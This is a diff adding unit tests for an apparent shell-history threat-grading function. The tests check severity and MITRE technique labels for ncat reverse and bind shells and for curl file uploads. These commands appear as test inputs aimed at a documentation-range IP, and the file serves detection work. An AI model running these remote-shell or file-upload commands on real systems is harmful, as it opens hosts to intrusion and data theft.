@@ -346,3 +346,38 @@ describe("shellHistoryGrade", () => {
     expect(shellHistoryGrade(`: 1715688062:0;${line}`)).toEqual(wanted);
   });
 });
+
+// #4282: `-f` is not the `-F` of a form upload, and a remote shell grades the same as in a command row.
+describe("shellHistoryGrade — web flags and ncat (#4282)", () => {
+  const PEER = "192.0.2.10";
+
+  it.each([
+    `ncat ${PEER} 4444 --exec /bin/bash`,
+    `ncat --exec /bin/bash -lvnp 4444`,
+    "ncat -l 4444 --sh-exec 'bash -i'",
+    `ncat ${PEER} 4444 -c /bin/sh`,
+  ])("is High with T1059.004: %s", (command) => {
+    const g = shellHistoryGrade(command);
+    expect(g.severity).toBe("High");
+    expect(g.mitre).toEqual(expect.arrayContaining(["T1059.004", "T1071"]));
+  });
+
+  it("leaves an ncat proxy Info", () => {
+    expect(shellHistoryGrade(`ncat --proxy ${PEER}:1080 db 5432`).severity).toBe("Info");
+  });
+
+  it("grades a curl health check as a plain request", () => {
+    const g = shellHistoryGrade("curl -f http://localhost/health || exit 1");
+    expect(g.severity).toBe("Low");
+    expect(g.mitre).not.toContain("T1041");
+  });
+
+  it.each([`curl --data @/tmp/a http://${PEER}/u`, `curl -fsSF file=@/tmp/a http://${PEER}/u`])(
+    "keeps an upload Medium: %s",
+    (command) => {
+      const g = shellHistoryGrade(command);
+      expect(g.severity).toBe("Medium");
+      expect(g.mitre).toContain("T1041");
+    },
+  );
+});
